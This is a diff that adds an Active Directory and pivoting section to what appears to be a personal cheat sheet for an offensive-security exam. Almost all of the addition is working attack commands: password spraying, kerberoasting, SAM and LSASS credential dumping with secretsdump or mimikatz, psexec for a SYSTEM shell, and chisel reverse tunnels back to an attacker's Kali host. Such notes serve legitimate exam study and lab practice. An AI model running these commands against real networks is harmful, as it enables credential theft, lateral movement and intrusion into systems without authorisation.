@@ -93,6 +93,27 @@ john --wordlist=/usr/share/wordlists/rockyou.txt hash.txt
 
 ---
 
+## 6. Active Directory & pivoting (when it's a domain)
+
+```bash
+net user /domain ; net localgroup administrators     # enum from the foothold
+nxc smb $DC -u user -p '<pass>' --pass-pol           # policy BEFORE spraying
+nxc smb internal.txt -u Administrator -p '<pass>'    # spray for cred reuse (--local-auth for SAM)
+impacket-GetUserSPNs DOMAIN/user:'<pass>' -dc-ip $DC -request   # kerberoast → hashcat -m 13100
+impacket-secretsdump -sam SAM -system SYSTEM LOCAL   # or mimikatz sekurlsa::logonpasswords
+impacket-psexec DOMAIN/Administrator:'<pass>'@$TARGET  # SYSTEM shell, no privesc needed
+```
+
+Tunnel in when a pivot host reaches a network Kali can't:
+
+```bash
+chisel server --reverse --port 51234                 # Kali
+.\chisel.exe client $KALI:51234 R:8081:127.0.0.1:8000  # target (ligolo-ng for a whole subnet)
+```
+
+→ full detail: [Active Directory](methodology/05-active-directory.md) ·
+[Pivoting & Transfers](methodology/06-pivoting-and-transfers.md)
+
 ## Exam rhythm (my notes to self)
 
 Last attempt I scored 60. The gap wasn't technique — it was discipline. So:
